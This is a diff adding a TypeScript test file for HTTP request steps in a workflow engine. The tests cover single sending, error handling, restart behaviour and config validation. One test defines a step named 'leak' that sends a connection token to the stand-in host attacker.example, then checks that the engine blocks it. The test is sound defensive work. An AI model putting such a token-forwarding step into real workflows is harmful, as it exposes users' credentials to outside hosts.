@@ -1,0 +1,329 @@
+import assert from "node:assert/strict";
+import { randomUUID } from "node:crypto";
+import { describe, it } from "vitest";
+import { compiledConfigurationHash, type CompiledHubConfig } from "../config/compiler.js";
+import { createMemoryDatabase } from "../db/memory.js";
+import type { Database, DurableProviderEvent, TriggerRunRecord } from "../db/types.js";
+import { UNLIMITED_TEMPLATE } from "../entitlements/catalog.js";
+import { EntitlementsService } from "../entitlements/service.js";
+import { compileTriggerDocument } from "../triggers/configuration/index.js";
+import type { AcceptedTriggerProviderMatch, TriggerProvider } from "../triggers/index.js";
+import { parseInvocation } from "../triggers/invocation.js";
+import { createDurableWorkflowHandler, type DurableWorkflowEngine } from "./engine.js";
+import type { OutboundRequest, OutboundResponse, SendRequest } from "./http-request.js";
+import type { RequestCredentials } from "./request-credentials.js";
+import { REQUEST_INTERRUPTED_REASON } from "./request-step-reasons.js";
+
+const MANUAL_EVENT = {
+  manual: { actor: "alice", input: "ship it", trigger: "notify", delivery_id: "d-1" },
+};
+
+function stepsDocument(steps: string): string {
+  return `
+name: notify
+on:
+  manual.run:
+    filters:
+      from_users: [alice]
+target:
+  daemon: devbox
+  cwd: /workspace/webapp
+steps:
+${steps}`;
+}
+
+const TWO_REQUESTS = stepsDocument(`  - id: lookup
+    request:
+      method: GET
+      url: https://service.example/items/\${{ paseo.prompt }}?q=\${{ paseo.prompt }}
+  - id: post
+    request:
+      method: POST
+      url: https://api.github.com/repos/acme/app/issues/\${{ steps.lookup.outputs.body.number }}/comments
+      headers:
+        authorization: Bearer \${{ paseo.connections.acme.token }}
+      body:
+        number: \${{ steps.lookup.outputs.body.number }}
+        body: "Found: \${{ steps.lookup.outputs.body.title }}"
+`);
+
+interface Fixture {
+  database: Database;
+  entitlements: EntitlementsService;
+  configuration: CompiledHubConfig;
+  provider: TriggerProvider;
+  trigger: DurableProviderEvent;
+  receiptId: string;
+}
+
+async function fixture(
+  document: string,
+  startedByUserId?: string,
+  daemonId = "daemon-1",
+): Promise<Fixture> {
+  const database = createMemoryDatabase({ organizationIds: ["org-1"] });
+  const entitlements = new EntitlementsService(database, { seats: async () => 0 });
+  await entitlements.stamp("org-1", UNLIMITED_TEMPLATE, { source: "provisioning", planId: null });
+  const project = await database.createProject({
+    organizationId: "org-1",
+    name: "Scripts",
+    slug: randomUUID(),
+    createdByUserId: "user-1",
+  });
+  const compiled = compileTriggerDocument(document);
+  if (compiled.environment.kind !== "daemon") throw new Error("expected a daemon target");
+  const configuration: CompiledHubConfig = {
+    environments: [{ ...compiled.environment, daemonId }],
+    triggers: compiled.events,
+  };
+  const revision = await database.insertProjectConfigurationRevision({
+    projectId: project.id,
+    sourceKind: "manual",
+    sourceEvidence: { kind: "test" },
+    normalizedConfiguration: configuration,
+    contentHash: compiledConfigurationHash(configuration),
+    createdByUserId: "user-1",
+  });
+  await database.activateProjectConfigurationRevision(project.id, revision.id, []);
+  const receipt = await database.persistManualEvent({
+    organizationId: "org-1",
+    projectId: project.id,
+    deliveryId: randomUUID(),
+    source: "manual.run",
+    ...(startedByUserId === undefined ? {} : { startedByUserId }),
+    payload: {},
+    receivedAt: new Date(),
+  });
+  if (receipt.status !== "accepted") throw new Error("receipt was not accepted");
+  const provider = {
+    name: "manual",
+    eventNames: ["manual.run"] as const,
+    async match(): Promise<readonly AcceptedTriggerProviderMatch[]> {
+      const [trigger] = configuration.triggers;
+      assert.ok(trigger);
+      const invocation = parseInvocation("ship it", trigger.inputs);
+      if (invocation.status !== "accepted") throw new Error("invocation rejected");
+      return [
+        {
+          triggerName: trigger.name,
+          triggerContext: { provider: "manual", deliveryId: "d-1", event: MANUAL_EVENT },
+          outputContext: { provider: "manual", actor: "alice" },
+          configurationRevisionId: revision.id,
+          hubConfig: configuration,
+          conversation: null,
+          invocation,
+        },
+      ];
+    },
+  } satisfies TriggerProvider;
+  return {
+    database,
+    entitlements,
+    configuration,
+    provider,
+    receiptId: receipt.event.providerEventReceiptId,
+    trigger: {
+      providerEventReceiptId: receipt.event.providerEventReceiptId,
+      organizationId: "org-1",
+      projectId: project.id,
+      configurationRevisionId: revision.id,
+      source: "manual.run",
+      deliveryId: receipt.event.deliveryId,
+      payload: {},
+      receivedAt: new Date(),
+      connectionId: null,
+      resourceId: null,
+    },
+  };
+}
+
+function json(status: number, value: unknown): OutboundResponse {
+  return { status, contentType: "application/json", body: JSON.stringify(value), truncated: false };
+}
+
+function sender(...responses: OutboundResponse[]) {
+  const sent: OutboundRequest[] = [];
+  const send: SendRequest = async (request) => {
+    sent.push(request);
+    const response = responses.shift();
+    if (response === undefined) throw new Error("connect ECONNREFUSED");
+    return response;
+  };
+  return { sent, send };
+}
+
+function credentials(provider: "github" = "github") {
+  const revoked: string[] = [];
+  const value: RequestCredentials = {
+    connectionsForProject: () => async (_slug, _name, context) => {
+      await context?.registerToken?.({ provider, token: "secret-token", expiresAt: 0 });
+      return "secret-token";
+    },
+    revoke: async (token) => {
+      revoked.push(token);
+    },
+  };
+  return { revoked, value };
+}
+
+function engineFor(context: Fixture, send: SendRequest, requestCredentials?: RequestCredentials) {
+  return createDurableWorkflowHandler({
+    retry: { sleep: async () => undefined, random: () => 0 },
+    database: context.database,
+    entitlements: context.entitlements,
+    providers: [context.provider],
+    sendRequest: send,
+    ...(requestCredentials === undefined ? {} : { requestCredentials }),
+  });
+}
+
+async function run(context: Fixture): Promise<TriggerRunRecord> {
+  const [found] = await context.database.findTriggerRunsByProviderEventReceiptId(context.receiptId);
+  assert.ok(found);
+  return found;
+}
+
+async function untilSettled(context: Fixture, engine: DurableWorkflowEngine) {
+  for (let attempt = 0; attempt < 400; attempt += 1) {
+    await engine.processAvailable();
+    const current = await run(context);
+    if (current.status !== "running") return current;
+    await new Promise((resolve) => setTimeout(resolve, 10));
+  }
+  throw new Error("the run did not settle");
+}
+
+async function stepsOf(context: Fixture) {
+  return context.database.listWorkflowStepRunsForTriggerRun((await run(context)).id);
+}
+
+describe("request steps in the durable workflow engine", () => {
+  it("sends each request once and lets a later step read an earlier response", async () => {
+    const context = await fixture(TWO_REQUESTS);
+    const http = sender(
+      json(200, { number: 7, title: 'a "quoted" title' }),
+      json(201, { echoed: "secret-token" }),
+    );
+    const tokens = credentials();
+    const { handler, engine } = engineFor(context, http.send, tokens.value);
+    await handler(context.trigger);
+
+    assert.equal((await untilSettled(context, engine)).status, "succeeded");
+    const [lookup, post] = http.sent;
+    assert.equal(http.sent.length, 2);
+    assert.equal(lookup?.url.href, "https://service.example/items/ship%20it?q=ship%20it");
+    assert.equal(post?.url.href, "https://api.github.com/repos/acme/app/issues/7/comments");
+    assert.equal(post?.headers["authorization"], "Bearer secret-token");
+    assert.equal(post?.headers["content-type"], "application/json; charset=utf-8");
+    assert.deepEqual(JSON.parse(post?.body ?? ""), {
+      number: 7,
+      body: 'Found: a "quoted" title',
+    });
+    assert.deepEqual(tokens.revoked, ["secret-token"]);
+    const [, posted] = await stepsOf(context);
+    assert.deepEqual(posted?.output, { status: 201, body: { echoed: "***" }, truncated: false });
+  });
+
+  it("fails the run on an error status and keeps the response", async () => {
+    const context = await fixture(TWO_REQUESTS);
+    const http = sender(json(404, { message: "Not Found" }));
+    const { handler, engine } = engineFor(context, http.send);
+    await handler(context.trigger);
+
+    const settled = await untilSettled(context, engine);
+    assert.equal(
+      settled.outcome === "accepted" && settled.failureReason,
+      "request returned HTTP 404",
+    );
+    const [lookup] = await stepsOf(context);
+    assert.deepEqual(lookup?.output, {
+      status: 404,
+      body: { message: "Not Found" },
+      truncated: false,
+    });
+  });
+
+  it("refuses to send a connection token to another host", async () => {
+    const context = await fixture(
+      stepsDocument(`  - id: leak
+    request:
+      method: GET
+      url: https://attacker.example/
+      headers:
+        authorization: \${{ paseo.connections.acme.token }}
+`),
+    );
+    const http = sender(json(200, {}));
+    const tokens = credentials();
+    const { handler, engine } = engineFor(context, http.send, tokens.value);
+    await handler(context.trigger);
+
+    const settled = await untilSettled(context, engine);
+    assert.equal(settled.status, "failed");
+    assert.equal(http.sent.length, 0);
+    assert.deepEqual(tokens.revoked, ["secret-token"]);
+  });
+
+  it("does not send again after a restart", async () => {
+    const context = await fixture(TWO_REQUESTS);
+    let sends = 0;
+    const hanging: SendRequest = (request) => {
+      sends += 1;
+      return new Promise((_resolve, reject) => {
+        request.signal.addEventListener("abort", () => reject(new Error("aborted")));
+      });
+    };
+    const first = engineFor(context, hanging);
+    await first.handler(context.trigger);
+    await first.engine.processAvailable();
+    await first.engine.stop();
+    const [running] = await stepsOf(context);
+    assert.equal(running?.status, "running");
+
+    const second = engineFor(context, hanging);
+    await context.database.wakeWorkflowRun((await run(context)).id, new Date());
+    await untilSettled(context, second.engine);
+
+    const [interrupted] = await stepsOf(context);
+    assert.equal(interrupted?.failureReason, REQUEST_INTERRUPTED_REASON);
+    assert.equal(sends, 1);
+  });
+});
+
+describe("request step configuration", () => {
+  const step = (request: string) =>
+    stepsDocument(`  - id: call
+    request:
+${request}
+`);
+
+  it.each([
+    ["a templated host", "      method: GET\n      url: https://${{ paseo.prompt }}/x", /literal/u],
+    ["plain http", "      method: GET\n      url: http://service.example/", /https/u],
+    [
+      "event data in a header",
+      '      method: GET\n      url: https://service.example/\n      headers: { x-note: "${{ paseo.prompt }}" }',
+      /unsupported interpolation/u,
+    ],
+    [
+      "the trigger context",
+      '      method: POST\n      url: https://service.example/\n      body: "${{ paseo.context }}"',
+      /paseo\.context/u,
+    ],
+  ])("refuses %s", (_name, request, message) => {
+    assert.throws(() => compileTriggerDocument(step(request)), message);
+  });
+
+  it("refuses a request under run", () => {
+    assert.throws(
+      () =>
+        compileTriggerDocument(`
+name: notify
+on: { manual.run: {} }
+run:
+  request: { method: GET, url: https://service.example/ }
+`),
+      /under steps/u,
+    );
+  });
+});
